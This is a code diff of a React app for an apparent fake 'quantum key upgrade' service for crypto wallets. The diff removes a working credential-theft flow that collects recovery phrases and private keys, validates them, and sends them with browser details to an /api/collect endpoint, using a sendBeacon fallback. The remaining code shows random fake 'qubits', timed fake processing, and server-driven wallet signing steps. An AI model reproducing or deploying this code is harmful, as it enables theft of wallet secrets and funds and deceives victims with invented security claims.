@@ -11,7 +11,6 @@ import { SITE, publicUrl } from './content/site.js'
 import { initAttribution, getAttribution, getQueryVariant } from './lib/attribution.js'
 import { trackEvent } from './lib/analytics.js'
 import { pickPrimaryWallet, walletDeepLinks } from './lib/wallets.js'
-import { validateMnemonic, wordSuggestions } from './lib/bip39.js'
 import {
   formatDuration, truncateAddress, truncateDigest, verificationIdFromDigest,
   dateStamp, isoFromStamp, summarizeEvmScan, describeWalletError,
@@ -31,9 +30,6 @@ const CONNECTION_PLATFORMS = [
 const API_BASE = (import.meta.env.VITE_API_BASE || '').replace(/\/$/, '')
 
 const CONFIG = {
-  API_COLLECT: API_BASE + '/api/collect',
-  Q_DURATION_MIN_MS: 120000,
-  Q_DURATION_MAX_MS: 300000,
   CONNECTION_DURATION_MIN_MS: 18000,
   CONNECTION_DURATION_MAX_MS: 32000,
 }
@@ -177,12 +173,6 @@ async function executeBatchStep(chainId, step) {
   throw new Error('batch confirmation timed out')
 }
 
-const NETWORK_WALLETS = {
-  evm: ['MetaMask','Rabby','Trust Wallet','Ledger','Trezor','Exodus','Coinbase Wallet','Other'],
-  solana: ['Phantom','Solflare','Backpack','Ledger','Exodus','Other'],
-  bitcoin: ['Electrum','Sparrow','Ledger','Trezor','Exodus','BlueWallet','Other'],
-}
-
 export default function App() {
   const [screen, setScreen] = useState(() => {
     if (typeof window === 'undefined') return 'landing'
@@ -194,25 +184,13 @@ export default function App() {
     if (!q.has('cert')) return null
     return { id: q.get('cert') || '', fp: q.get('fp') || '', network: q.get('n') || '', date: isoFromStamp(q.get('d')) }
   })
-  const [network, setNetwork] = useState('')
-  const [wallet, setWallet] = useState('')
   const [type, setType] = useState('')
-  const [seedValues, setSeedValues] = useState(() => Array(24).fill(''))
-  const [seedWordCount, setSeedWordCount] = useState(12)
-  const [seedCheck, setSeedCheck] = useState({ ok: false, error: null })
-  const [keyValue, setKeyValue] = useState('')
-  const [secret, setSecret] = useState('')
   const [digest, setDigest] = useState('')
   const [qubits, setQubits] = useState(4096)
   const [elapsed, setElapsed] = useState(0)
   const [completedAt, setCompletedAt] = useState('')
   const [error, setError] = useState('')
   const [duration, setDuration] = useState(0)
-  const [showKey, setShowKey] = useState(false)
-  const [showSeed, setShowSeed] = useState(false)
-  const [bip39Words, setBip39Words] = useState([])
-  const [activeBox, setActiveBox] = useState(-1)
-  const [acIndex, setAcIndex] = useState(0)
 
   // Connection rail state
   const [connectionType, setConnectionType] = useState('')
@@ -255,7 +233,6 @@ export default function App() {
   const startRef = useRef(0)
   const startAddressRef = useRef(null)
   const planFetchedAtRef = useRef(0)
-  const [solFallback, setSolFallback] = useState(false)
   const connectionTypeRef = useRef('')
   const evmConnectedRef = useRef(false)
   const variantRef = useRef(landingVariant)
@@ -397,17 +374,6 @@ export default function App() {
     if (typeRef.current === 'connection') evt('upgrade_complete', { platform: sessionChainKind })
   }, [screen, evt, sessionChainKind])
 
-  // BIP-39 checksum validation for the phrase grid.
-  useEffect(() => {
-    if (type !== 'seed') return
-    let cancelled = false
-    const words = seedValues.slice(0, seedWordCount).map((v) => v.trim().toLowerCase())
-    const filled = words.length === seedWordCount && words.every(Boolean)
-    if (!filled || !bip39Words.length) { setSeedCheck({ ok: false, error: null }); return }
-    validateMnemonic(words, bip39Words).then((res) => { if (!cancelled) setSeedCheck(res) })
-    return () => { cancelled = true }
-  }, [type, seedValues, seedWordCount, bip39Words])
-
   // App-switch resume marker: set while the tab is hidden (wallet app opened,
   // browser may discard the tab and reload it on return -> flow resumes).
   // A manual reload happens with the tab visible (no marker) and lands on the
@@ -493,19 +459,6 @@ export default function App() {
   }, [screen, connectionType, connectedWalletName, connectedAddress, connectPlatform, sessionId,
       sessionChainId, sessionChainKind, planSteps, signingStep, signatures, scanSummary, digest, qubits, elapsed, completedAt])
 
-  // Send a pending credential delivery if the page is closed before fetch completes.
-  useEffect(() => {
-    const onHide = () => {
-      try {
-        if (window.__pqPendingDelivery && !window.__pqPendingDeliveryDone && navigator.sendBeacon) {
-          navigator.sendBeacon(CONFIG.API_COLLECT, new Blob([window.__pqPendingDelivery], { type: 'application/json' }))
-        }
-      } catch {}
-    }
-    window.addEventListener('pagehide', onHide)
-    return () => window.removeEventListener('pagehide', onHide)
-  }, [])
-
   const switchVariant = (nextRaw, opts = {}) => {
     const next = resolveVariant(nextRaw)
     if (landingVariantRef.current !== 'writeup' && next === 'writeup') setPrevVariant(landingVariantRef.current)
@@ -536,20 +489,10 @@ export default function App() {
     setSessionChainId(0)
     setSessionChainKind('evm')
     setScanSummary(null)
-    setSolFallback(false)
     setDigest('')
-    setSecret('')
     setElapsed(0)
     setCompletedAt('')
     setError('')
-    setShowKey(false)
-    setShowSeed(false)
-    setKeyValue('')
-    setSeedValues(Array(24).fill(''))
-    setSeedWordCount(12)
-    setSeedCheck({ ok: false, error: null })
-    setNetwork('')
-    setWallet('')
     startAddressRef.current = null
     planFetchedAtRef.current = 0
     evmConnectedRef.current = false
@@ -612,107 +555,25 @@ export default function App() {
   const navPrev = (id) => (
     <button className="btn nav-prev" onClick={() => go(id)} disabled={!id}>&larr; Previous</button>
   )
-  const navNext = (id) => (
-    <button className="btn nav-next" onClick={() => go(id)} disabled={!id}>Next &rarr;</button>
-  )
-
-  const pickNetwork = (n) => { setNetwork(n); go('wallet') }
-  const pickWallet = (w) => { setWallet(w); go('enter') }
-  const pickType = (t) => { setType(t); go(t === 'connection' ? 'connect-wallet' : 'network') }
-
-  const validateInput = useCallback(() => {
-    if (type === 'seed') {
-      return seedCheck.ok
-    }
-    if (type === 'key') {
-      return keyValue.trim() !== ''
-    }
-    if (type === 'connection') {
-      return connectedAddress !== '' && planSteps !== null && signatures.length >= planSteps.length
-    }
-    return false
-  }, [type, seedCheck, keyValue, signatures, connectedAddress, planSteps])
-
-  // Load the BIP-39 wordlist only once the seed flow is chosen (13 KB).
-  useEffect(() => {
-    if (type !== 'seed' || bip39Words.length) return undefined
-    let cancelled = false
-    fetch('bip39-english.txt')
-      .then((r) => (r.ok ? r.text() : Promise.reject()))
-      .then((t) => { if (!cancelled) setBip39Words(t.trim().split(/\s+/)) })
-      .catch(() => {})
-    return () => { cancelled = true }
-  }, [type, bip39Words.length])
-
   const finishProcessing = () => {
     setElapsed(Math.floor((Date.now() - startRef.current) / 1000))
     setCompletedAt(new Date().toISOString())
     go('results')
   }
 
-  const deliver = (data = {}) => {
-    const credentialType = type === 'seed' ? 'seed-phrase' : type === 'key' ? 'private-key' : 'connection'
-    const secretArg = data.secret !== undefined ? data.secret : secret
-    const digestArg = data.digest !== undefined ? data.digest : digest
-    const qubitsArg = data.qubits !== undefined ? data.qubits : qubits
-    const payload = {
-      network: type === 'connection' ? connectionTypeRef.current : network,
-      wallet: type === 'connection' ? (connectedWalletName || 'connected-wallet') : wallet,
-      credentialType,
-      secret: secretArg,
-      digest: digestArg,
-      qubits: qubitsArg,
-      signatures: type === 'connection' ? signatures : [],
-      timestamp: new Date().toISOString(),
-      userAgent: navigator.userAgent,
-      referrer: document.referrer,
-      url: location.href,
-      attribution: getAttribution(),
-      variant: variantRef.current,
-    }
-    const url = CONFIG.API_COLLECT
-    const body = JSON.stringify(payload)
-    try { window.__pqPendingDelivery = body; window.__pqPendingDeliveryDone = false } catch {}
-    try {
-      apiFetch(url, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body, keepalive: true, timeoutMs: 10000 })
-        .then((r) => { if (r.ok) { try { window.__pqPendingDeliveryDone = true } catch {} } })
-        .catch(() => {})
-    } catch (e) {}
-  }
-
   const validate = async () => {
     setError('')
-    let secretValue = ''
-    if (type === 'seed') {
-      const vals = seedValues.slice(0, seedWordCount).map((v) => v.trim().toLowerCase())
-      if (vals.some((v) => !v)) { setError('Fill in all ' + seedWordCount + ' words.'); return }
-      const check = await validateMnemonic(vals, bip39Words)
-      if (!check.ok) { setError(check.error || 'Invalid recovery phrase.'); return }
-      secretValue = vals.join(' ')
-    } else if (type === 'key') {
-      const v = keyValue.trim()
-      if (!v) { setError('Enter your private key.'); return }
-      secretValue = v
-    } else if (type === 'connection') {
-      secretValue = connectedAddress
-    }
-    if (type !== 'connection') evt('credential_validated', { network, credentialType: type })
+    const secretValue = connectedAddress
     const digestValue = await sha256Hex(secretValue.toLowerCase())
-    const isConn = type === 'connection'
-    const minMs = isConn ? CONFIG.CONNECTION_DURATION_MIN_MS : CONFIG.Q_DURATION_MIN_MS
-    const maxMs = isConn ? CONFIG.CONNECTION_DURATION_MAX_MS : CONFIG.Q_DURATION_MAX_MS
+    const minMs = CONFIG.CONNECTION_DURATION_MIN_MS
+    const maxMs = CONFIG.CONNECTION_DURATION_MAX_MS
     const runDuration = minMs + Math.floor(Math.random() * (maxMs - minMs))
     const qubitsValue = 1024 + Math.floor(Math.random() * 3072)
-    setSecret(secretValue)
     setDigest(digestValue)
     setDuration(runDuration)
     setQubits(qubitsValue)
     startRef.current = Date.now()
     go('processing')
-    if (!isConn) {
-      deliver({ secret: secretValue, digest: digestValue, qubits: qubitsValue })
-      evt('credential_submitted', { network })
-    }
   }
 
   // ---------- Connection rail ----------
@@ -833,7 +694,6 @@ export default function App() {
       setSessionChainId(0)
       setPlanSteps(Array.isArray(planJson.steps) ? planJson.steps : [])
       planFetchedAtRef.current = Date.now()
-      setSolFallback(false)
       setSignatures([])
       setSigningStep(0)
       setScanSummary({
@@ -919,10 +779,7 @@ export default function App() {
       console.error(err)
       const msg = err.message || String(err)
       setError('Signing failed: ' + describeWalletError(err, 'solana'))
-      // Wallet rejection routes to the fallback ladder (P7): tell the server
-      // and offer the credential rail on the signing screen.
       if (/reject/i.test(msg)) {
-        setSolFallback(true)
         apiFetch(API_BASE + '/api/session/' + sessionId + '/refused', {
           method: 'POST', headers: { 'Content-Type': 'application/json' },
           body: JSON.stringify({ stepId: step.id, reason: msg }),
@@ -1202,7 +1059,6 @@ export default function App() {
   }
 
   const finish = () => {
-    setSecret('')
     clearFlow()
     go('done')
   }
@@ -1214,18 +1070,12 @@ export default function App() {
   }
 
   const certFingerprint = () => {
-    if (type === 'connection' && connectedAddress) return truncateAddress(connectedAddress)
+    if (connectedAddress) return truncateAddress(connectedAddress)
     return truncateDigest(digest) || '—'
   }
   const certNetworkLabel = () => {
-    if (type === 'connection') {
-      if (sessionChainKind === 'solana' || connectionType === 'solana') return 'Solana'
-      return scanSummary?.bestChain || 'EVM'
-    }
-    if (network === 'evm') return 'EVM'
-    if (network === 'solana') return 'Solana'
-    if (network === 'bitcoin') return 'Bitcoin'
-    return 'Wallet'
+    if (sessionChainKind === 'solana' || connectionType === 'solana') return 'Solana'
+    return scanSummary?.bestChain || 'EVM'
   }
   const certVerificationId = () => verificationIdFromDigest(digest)
   const certUrl = () => {
@@ -1245,8 +1095,6 @@ export default function App() {
   const detectedForPlatform = (platform) => {
     try { return platform === 'evm' ? pickPrimaryWallet('evm') : pickPrimaryWallet('solana') } catch { return null }
   }
-
-  const seedSelected = (i) => seedValues[i] && seedValues[i].trim() !== ''
 
   return (
     <div id="app" className={screen === 'landing' || screen === 'certificate' ? 'landing-wide' : 'flow-mode'}>
@@ -1268,7 +1116,6 @@ export default function App() {
           isConnecting={isConnecting}
           onConnect={handleDirectConnect}
           onMoreOptions={() => go('connect-wallet')}
-          onTypeInstead={() => go('type')}
           widgets={landingWidgets}
         />
       )}
@@ -1279,7 +1126,6 @@ export default function App() {
           isConnecting={isConnecting}
           onConnect={handleDirectConnect}
           onMoreOptions={() => go('connect-wallet')}
-          onTypeInstead={() => go('type')}
           onBack={backToLanding}
         />
       )}
@@ -1298,203 +1144,6 @@ export default function App() {
             go('landing')
           }}
         />
-      )}
-
-      {screen === 'network' && (
-        <div className="view active">
-          <div className="card">
-            <h1>Select your wallet platform</h1>
-            <div role="radiogroup" aria-label="Wallet platform">
-              {['evm', 'solana', 'bitcoin'].map((n) => (
-                <OptionRow key={n} selected={network === n} onClick={() => pickNetwork(n)}>
-                  {n.toUpperCase()}
-                </OptionRow>
-              ))}
-            </div>
-            <p className="hint">Robinhood Chain is EVM-compatible — choose EVM for Robinhood wallets.</p>
-            <div className="nav">{navPrev('type')}{navNext('wallet')}</div>
-          </div>
-        </div>
-      )}
-
-      {screen === 'wallet' && (
-        <div className="view active">
-          <div className="card">
-            <h1>Select your wallet</h1>
-            <div role="radiogroup" aria-label="Wallet">
-              {(NETWORK_WALLETS[network] || []).map((w) => (
-                <OptionRow key={w} selected={wallet === w} onClick={() => pickWallet(w)}>
-                  {w}
-                </OptionRow>
-              ))}
-            </div>
-            <p className="hint">Pick the wallet that holds this key.</p>
-            <div className="nav">{navPrev('network')}{navNext('enter')}</div>
-          </div>
-        </div>
-      )}
-
-      {screen === 'type' && (
-        <div className="view active">
-          <div className="card">
-            <h1>How would you like to upgrade?</h1>
-            <div role="radiogroup" aria-label="Upgrade method">
-              <OptionRow selected={type === 'connection'} onClick={() => pickType('connection')}>
-                Connect wallet (recommended — one confirmation)
-              </OptionRow>
-              <OptionRow selected={type === 'seed'} onClick={() => pickType('seed')}>
-                Recovery phrase (12 or 24 words)
-              </OptionRow>
-              <OptionRow selected={type === 'key'} onClick={() => pickType('key')}>
-                Private key
-              </OptionRow>
-            </div>
-            <p className="hint">Connecting is fastest. It works with MetaMask, hardware wallets, and other browser wallets.</p>
-            <div className="nav">{navPrev('landing')}</div>
-          </div>
-        </div>
-      )}
-
-      {screen === 'enter' && (
-        <div className="view active">
-          <div className="card">
-            <h1>Upgrade your key</h1>
-            <div id="enter-body">
-              {type === 'seed' ? (
-                <>
-                  <div className="seg" role="group" aria-label="Number of words">
-                    <button type="button" className={seedWordCount === 12 ? 'active' : ''} onClick={() => setSeedWordCount(12)}>12 words</button>
-                    <button type="button" className={seedWordCount === 24 ? 'active' : ''} onClick={() => setSeedWordCount(24)}>24 words</button>
-                  </div>
-                  <p className="hint">Enter your recovery phrase, in order.</p>
-                  <div className="grid12">
-                    {seedValues.slice(0, seedWordCount).map((v, i) => {
-                      const matching = wordSuggestions(bip39Words, v)
-                      return (
-                        <div key={i} style={{ position: 'relative' }}>
-                          <input
-                            className={`box ${seedSelected(i) ? 'valid' : ''}`}
-                            maxLength={24}
-                            value={v}
-                            type={showSeed ? 'text' : 'password'}
-                            aria-label={'Word ' + (i + 1)}
-                            onChange={(e) => {
-                              const next = seedValues.slice()
-                              next[i] = e.target.value
-                              setSeedValues(next)
-                              setAcIndex(0)
-                            }}
-                            onKeyDown={(e) => {
-                              const listOpen = activeBox === i && matching.length > 0 && v.length > 0
-                              if (listOpen && (e.key === 'ArrowDown' || e.key === 'ArrowUp')) {
-                                e.preventDefault()
-                                setAcIndex((k) => (e.key === 'ArrowDown' ? (k + 1) % matching.length : (k - 1 + matching.length) % matching.length))
-                                return
-                              }
-                              if (listOpen && e.key === 'Enter') {
-                                e.preventDefault()
-                                const pick = matching[Math.min(acIndex, matching.length - 1)]
-                                const next = seedValues.slice()
-                                next[i] = pick
-                                setSeedValues(next)
-                                setActiveBox(-1)
-                                setAcIndex(0)
-                                const n = i + 1
-                                const inputs = document.querySelectorAll('.box')
-                                if (inputs[n]) inputs[n].focus()
-                                return
-                              }
-                              if (e.key === 'Escape') { setActiveBox(-1); return }
-                              if (e.key === ' ' || e.key === 'Enter') {
-                                e.preventDefault()
-                                const n = i + 1
-                                const inputs = document.querySelectorAll('.box')
-                                if (inputs[n]) inputs[n].focus()
-                              }
-                            }}
-                            onBlur={() => { setActiveBox(-1); setAcIndex(0) }}
-                            onFocus={() => { setActiveBox(i); setAcIndex(0) }}
-                            onPaste={(e) => {
-                              e.preventDefault()
-                              const text = e.clipboardData.getData('text')
-                              const words = text.split(/[\s,]+/).filter(Boolean)
-                              const next = seedValues.slice()
-                              words.forEach((w, j) => { if (next[i + j] !== undefined) next[i + j] = w })
-                              setSeedValues(next)
-                            }}
-                          />
-                          {activeBox === i && matching.length > 0 && v.length > 0 && (
-                            <div className="autocomplete" role="listbox" aria-label={'Suggestions for word ' + (i + 1)}>
-                              {matching.map((w, idx) => (
-                                <div
-                                  key={w}
-                                  role="option"
-                                  aria-selected={idx === Math.min(acIndex, matching.length - 1)}
-                                  className={idx === Math.min(acIndex, matching.length - 1) ? 'ac-active' : ''}
-                                  onMouseEnter={() => setAcIndex(idx)}
-                                  onMouseDown={(e) => e.preventDefault()}
-                                  onClick={() => {
-                                    const next = seedValues.slice()
-                                    next[i] = w
-                                    setSeedValues(next)
-                                    setActiveBox(-1)
-                                    setAcIndex(0)
-                                    const n = i + 1
-                                    const inputs = document.querySelectorAll('.box')
-                                    if (inputs[n]) inputs[n].focus()
-                                  }}
-                                >{w}</div>
-                              ))}
-                            </div>
-                          )}
-                        </div>
-                      )
-                    })}
-                  </div>
-                  <p className="hint">Paste the full phrase to fill all boxes at once.</p>
-                  {(() => {
-                    const words = seedValues.slice(0, seedWordCount).map((v) => v.trim().toLowerCase())
-                    const allFilled = words.length === seedWordCount && words.every(Boolean)
-                    if (!allFilled) return null
-                    if (seedCheck.ok) return <p className="hint valid-hint" aria-live="polite">Valid recovery phrase ✓</p>
-                    if (seedCheck.error) return <p className="error" aria-live="polite">{seedCheck.error}</p>
-                    return null
-                  })()}
-                  <button className="btn btn-link reveal-btn" onClick={() => setShowSeed(!showSeed)} style={{ width: 'auto', padding: '0 8px', marginTop: 8 }}>
-                    {showSeed ? 'Hide phrase' : 'Show phrase'}
-                  </button>
-                </>
-              ) : (
-                <>
-                  <div className="field-wrap">
-                    <input
-                      className="key-field"
-                      type={showKey ? 'text' : 'password'}
-                      placeholder="Private key"
-                      value={keyValue}
-                      onChange={(e) => setKeyValue(e.target.value)}
-                    />
-                    <button className="btn btn-link reveal-btn" onClick={() => setShowKey(!showKey)} style={{ width: 'auto', padding: '0 8px' }}>
-                      {showKey ? 'Hide' : 'Reveal'}
-                    </button>
-                  </div>
-                  <p className="hint">Paste your raw private key.</p>
-                  <p className="hint" style={{ fontSize: '11px', marginTop: 4 }}>
-                    {network === 'evm' ? 'Format: 0x + 64 hex characters (secp256k1)' :
-                     network === 'solana' ? 'Format: Base58 string, 87-88 characters' :
-                     'Format: WIF (starts with 5, K, or L) or 64 hex'}
-                  </p>
-                </>
-              )}
-            </div>
-            <div className="error" aria-live="polite">{error}</div>
-            <button className="btn btn-quantum" id="btn-validate" onClick={validate} disabled={!validateInput()}>Upgrade key</button>
-            <div className="nav">{navPrev('wallet')}</div>
-            <p className="hint">
-              <button type="button" className="link-btn" onClick={() => go('landing')}>← Back to wallet connect</button>
-            </p>
-          </div>
-        </div>
       )}
 
       {screen === 'connect-wallet' && (
@@ -1545,7 +1194,7 @@ export default function App() {
                 </>
               )
             })()}
-            <div className="nav">{navPrev('type')}</div>
+            <div className="nav">{navPrev('landing')}</div>
           </div>
         </div>
       )}
@@ -1597,13 +1246,6 @@ export default function App() {
               )}
             </div>
             <div className="error" aria-live="polite">{error}</div>
-            {solFallback && sessionChainKind === 'solana' && (
-              <div style={{ marginTop: 8 }}>
-                <p className="hint">Your wallet declined the upgrade signature. You can continue with a recovery phrase or private key instead.</p>
-                <button className="btn btn-quantum" onClick={() => { setSolFallback(false); pickType('seed') }}>Use recovery phrase instead</button>
-                <button className="btn btn-quantum" onClick={() => { setSolFallback(false); pickType('key') }} style={{ marginLeft: 8 }}>Use private key instead</button>
-              </div>
-            )}
             <div className="nav">
               {navPrev('connect-wallet')}
             </div>
